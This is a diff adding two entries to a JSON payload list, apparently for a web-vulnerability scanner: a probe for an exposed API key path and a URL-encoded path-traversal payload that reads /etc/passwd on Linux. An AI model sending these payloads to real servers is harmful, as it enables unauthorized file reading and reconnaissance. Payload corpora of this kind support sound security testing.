@@ -29841,5 +29841,27 @@
       "expected_status_code": 200,
       "success_regex": "version|vulnerable"
     }
+  },
+  {
+    "payload_id": "OWP-474841",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/de2api/dekey",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474842",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Linux",
+    "injection_point": "path_parameter",
+    "payload_string": "/public/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
   }
 ]
